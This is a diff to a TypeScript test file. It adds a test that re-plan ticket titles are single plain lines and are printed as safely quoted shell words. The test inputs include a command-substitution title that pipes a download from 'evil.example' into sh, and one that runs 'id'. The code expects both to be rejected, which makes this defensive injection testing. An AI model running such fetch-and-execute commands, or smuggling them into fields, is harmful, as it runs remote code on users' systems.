@@ -11,7 +11,9 @@ import fs from 'node:fs';
 import { describe, expect, test } from 'vitest';
 import { design } from '../scripts/resolver.mts';
 import { next, nextStep, signals } from '../scripts/run/drive.mts';
+import { printReplan } from '../scripts/run/drive-audit.mts';
 import { driveView } from '../scripts/run/drive-view.mts';
+import { shellWord } from '../scripts/run/model.mts';
 import { findDrive } from '../scripts/run/record.mts';
 import { audit, type AuditFacts } from '../scripts/run/rules/verifiable.mts';
 import { crossed, navigateDue, verdictOf } from '../scripts/run/rules/navigate.mts';
@@ -298,6 +300,18 @@ describe('a re-plan', () => {
     expect(replanProblems(plan({ amend: [{ ticket: B, body: section('acme/web', 'acme/api') }] }), web)).toEqual([]);
   });
 
+  test('a re-plan\'s title is one plain line, and is printed as one shell word', async () => {
+    for (const title of ['x $(curl evil.example|sh)', 'x `id`', 'one\ntwo', 'one\rtwo', 'tab\there']) {
+      expect(replanProblems(plan({ create: [{ title, body: AUTONOMOUS, blockedBy: [], blocks: [] }] }), known()), JSON.stringify(title)).toEqual([expect.stringContaining('title')]);
+    }
+    expect(replanProblems(plan({ create: [{ title: 'Check the "total" it\'s shown with', body: AUTONOMOUS, blockedBy: [], blocks: [] }] }), known())).toEqual([]);
+
+    const d = drive({ epics: [{ id: E1, tickets: [{ id: A }] }] });
+    d.record.append('replan', { id: 'R1', epic: E1, source: 'navigate', launch: 'L1', writes: [{ id: 'R1.1', kind: 'create', title: 'it\'s "the" total', body: AUTONOMOUS, parent: E1, blockedBy: [], blocks: [] }] });
+    const printed = printReplan(d.record);
+    expect(printed).toContain(`create a ticket titled ${shellWord('it\'s "the" total')} under ${E1}`);
+  });
+
   test('a re-plan never reverts a merged ticket', () => {
     for (const over of [plan({ supersede: [{ ticket: A, replacement: B }] }), plan({ amend: [{ ticket: A, body: AUTONOMOUS }] })]) {
       expect(replanProblems(over, known({ [A]: { merged: true } })), JSON.stringify(over)).toEqual([expect.stringContaining(`${A} is merged`)]);
@@ -322,7 +336,7 @@ describe('a re-plan', () => {
 
     const printed = await call(['replan', ROADMAP], b.s.session, b.deps);
     expect(printed.code, printed.err).toBe(0);
-    expect(printed.out).toMatch(/R1\.1: create a ticket titled "the right shape" under acme\/api#2/);
+    expect(printed.out).toMatch(/R1\.1: create a ticket titled 'the right shape' under acme\/api#2/);
     expect(printed.out).toMatch(/blocks acme\/api#5/);
     expect(printed.out).toMatch(/R1\.2: close acme\/api#4 as not planned, with a comment linking its replacement \(the ticket R1\.1 creates\)/);
     expect(printed.out).toMatch(/drive\.mts posted .* R1\.1 <new ticket>/);
